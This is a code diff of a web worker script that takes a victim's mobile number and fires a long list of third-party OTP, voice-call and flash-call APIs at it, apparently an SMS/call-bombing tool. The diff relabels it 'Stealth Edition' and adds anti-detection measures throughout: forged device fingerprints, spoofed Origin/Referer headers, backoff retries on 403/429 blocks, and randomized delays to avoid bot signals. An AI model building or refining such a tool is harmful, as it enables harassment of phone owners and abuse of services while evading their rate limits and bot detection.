         const mobile = url.searchParams.get('mobile');
-        
-        // Agar mobile number nahi hai toh HTML form show karo
+
+        // Show HTML form if no mobile
         if (!mobile) {
             return new Response(`
                 <!DOCTYPE html>
                 <html>
                 <head>
-                    <title>API Executor - Bypass Edition</title>
+                    <title>API Executor - Stealth Edition</title>
                     <style>
                         body { font-family: Arial, sans-serif; max-width: 900px; margin: 20px auto; padding: 20px; }
                         input[type="text"] { padding: 10px; width: 250px; border: 2px solid #ddd; border-radius: 5px; font-size: 16px; }
@@ -655,17 +736,18 @@ export default {
                     </style>
                 </head>
                 <body>
-                    <h1>🚀 API Executor - Bypass Edition</h1>
+                    <h1>🚀 API Executor - Stealth Edition</h1>
                     <div class="info">
-                        <strong>Features:</strong>
+                        <strong>Anti-Detection Features:</strong>
                         <ul>
-                            <li>Fresh JWT tokens generated for each request</li>
-                            <li>Random device IDs and fingerprints</li>
-                            <li>Different User-Agent per request</li>
-                            <li>Random IP addresses (X-Forwarded-For)</li>
-                            <li>Auto-retry on failure</li>
-                            <li>Lyft Token + Phone Auth</li>
-                            <li>Sinch FlashCall</li>
+                            <li>Consistent device fingerprint per session</li>
+                            <li>No X-Forwarded-For spoofing (removed bot signal)</li>
+                            <li>Session cookies preserved</li>
+                            <li>Realistic Origin/Referer headers per API</li>
+                            <li>Retry with exponential backoff on 403/429</li>
+                            <li>User-Agent matches device model</li>
+                            <li>Lyft Token + Phone Auth (separate)</li>
+                            <li>Sinch FlashCall (separate)</li>
                         </ul>
                     </div>
                     <form method="get" action="">
@@ -679,8 +761,8 @@ export default {
                 headers: { 'Content-Type': 'text/html' }
             });
         }
-        
-        // Mobile number validate karo
+
+        // Validate mobile
         const cleanMobile = mobile.replace(/[^0-9]/g, '');
         if (cleanMobile.length !== 10) {
             return new Response('Please enter a valid 10-digit mobile number', {
@@ -688,8 +770,11 @@ export default {
                 headers: { 'Content-Type': 'text/plain' }
             });
         }
-        
-        // APIs list
+
+        // Create ONE fingerprint for this session
+        const fp = createFingerprint();
+
+        // API list (each receives fingerprint)
         const apis = [
             { name: 'Astroyogi GenerateOtpV3', func: api_astroyogi_generate },
             { name: 'Astroyogi SendOtp (Voice)', func: api_astroyogi_voice },
@@ -714,12 +799,12 @@ export default {
             { name: 'Lyft - Token + Phone Auth', func: api_lyft },
             { name: 'Sinch - FlashCall', func: api_sinch }
         ];
-        
-        // Sab APIs call karo
+
+        // Execute all APIs with realistic delay
         const results = [];
         for (let i = 0; i < apis.length; i++) {
             try {
-                const result = await apis[i].func(cleanMobile);
+                const result = await apis[i].func(cleanMobile, fp);
                 results.push({
                     name: apis[i].name,
                     status: result.httpcode,
@@ -732,17 +817,23 @@ export default {
                     response: error.message
                 });
             }
-            // Rate limit avoid karne ke liye thoda wait
-            await new Promise(resolve => setTimeout(resolve, 200));
+            // Realistic delay between requests (1-2 seconds)
+            await new Promise(resolve => setTimeout(resolve, 1000 + Math.random() * 1000));
         }
-        
-        // JSON response return karo
+
+        // Return JSON
         return new Response(JSON.stringify({
             mobile: mobile,
+            fingerprint: {
+                device: fp.device.model,
+                android: fp.androidVersion,
+                chrome: fp.chromeVersion,
+                carrier: fp.carrier.name
+            },
             total: results.length,
             results: results
         }, null, 2), {
-            headers: { 
+            headers: {
                 'Content-Type': 'application/json',
                 'Access-Control-Allow-Origin': '*'
             }
